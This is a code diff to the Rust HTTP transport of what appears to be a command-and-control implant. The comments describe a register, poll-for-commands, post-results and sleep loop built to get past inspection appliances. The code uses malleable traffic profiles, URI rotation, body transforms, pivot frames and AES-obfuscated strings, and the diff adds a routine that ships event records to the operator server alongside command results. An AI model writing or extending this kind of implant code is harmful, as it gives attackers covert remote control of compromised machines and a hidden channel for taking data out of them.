@@ -6,12 +6,12 @@
 // inspection appliances.
 //
 // Flow:
-//   1. POST /register with ClientHello -> receive session token
-//   2. Loop:
-//      a. GET /<poll_uri> with token in X-Request-ID header -> receive commands
-//      b. Process commands
-//      c. POST /<result_uri> with results in body
-//      d. Sleep
+// 1. POST /register with ClientHello -> receive session token
+// 2. Loop:
+// a. GET /<poll_uri> with token in X-Session-Token header -> receive commands
+// b. Process commands
+// c. POST /<result_uri> with results in body
+// d. Sleep
 //
 // Increased request timeout from 30 s -> 120 s so that
 // large file-transfer operations do not trigger premature reconnects
@@ -364,15 +364,26 @@ pub fn split_inbound(body: &[u8]) -> Result<PollBatch, String> {
 pub enum OutboundItem {
     Result(CommandResponse),
     Pivot(PivotFrame),
+    DepEvent(crate::common::DepEvent),
 }
 
 /// Classify one drained outbound payload. PivotFrame first, mirroring the
-/// raw-stream writer path; anything else must be a CommandResponse.
+/// raw-stream writer path; then CommandResponse (both positional seqs).
+/// DepEvent is a named JSON object ({"type":"dep_event",...}) and cannot
+/// parse as either seq form, so it is tried last.
 pub fn classify_outbound(data: &[u8]) -> Option<OutboundItem> {
     if let Ok(frame) = serde_json::from_slice::<PivotFrame>(data) {
         return Some(OutboundItem::Pivot(frame));
     }
-    serde_json::from_slice::<CommandResponse>(data).ok().map(OutboundItem::Result)
+    if let Ok(resp) = serde_json::from_slice::<CommandResponse>(data) {
+        return Some(OutboundItem::Result(resp));
+    }
+    if let Ok(ev) = serde_json::from_slice::<crate::common::DepEvent>(data) {
+        if ev.r#type == "dep_event" {
+            return Some(OutboundItem::DepEvent(ev));
+        }
+    }
+    None
 }
 
 /// Shared result/ pivot POST path: serialize happened at the caller, the
@@ -484,6 +495,26 @@ pub async fn send_result_profile(
     Ok(())
 }
 
+/// POST one dep_event ledger record through the result path. Dep events
+/// ride the same POST block as command results; the server distinguishes
+/// them by the {"type":"dep_event"} object shape.
+pub async fn send_dep_event(
+    client: &Client,
+    base: &str,
+    token: &str,
+    event: &crate::common::DepEvent,
+    rotator: &mut UriRotator,
+    profile: &MalleableProfile,
+) -> Result<(), HttpFailure> {
+    let block = &profile.http_post;
+    let json = serde_json::to_vec(event)
+        .map_err(|e| HttpFailure::Transport(format!("{} {}", aes_str!("Serialize:"), e)))?;
+    let body = apply_body_transform(&json, &block.data_transform);
+    post_transformed(client, base, token, &rotator.result_uri(profile), block, body).await?;
+    rotator.note_result_ok(profile);
+    Ok(())
+}
+
 /// POST a serialized pivot frame upstream. Pivot frames are live
 /// socket data: they deliberately bypass the Outbox, because replaying a
 /// stale frame after a reconnect would corrupt the linked stream.
@@ -554,7 +585,7 @@ impl Outbox {
             match self.entries.pop_front() {
                 Some((old, _)) => {
                     self.bytes = self.bytes.saturating_sub(entry_size(&old));
-                    if debug { eprintln!("{}", aes_str!("[-] Outbox full - dropped oldest queued result")); }
+                    if debug { crate::debug_eprintln!("{}", aes_str!("[-] Outbox full - dropped oldest queued result")); }
                 }
                 None => break,
             }
@@ -585,7 +616,7 @@ impl Outbox {
             false
         };
         if exhausted {
-            if debug { eprintln!("{}", aes_str!("[-] Outbox: result dropped after max send attempts")); }
+            if debug { crate::debug_eprintln!("{}", aes_str!("[-] Outbox: result dropped after max send attempts")); }
             self.pop();
         }
     }
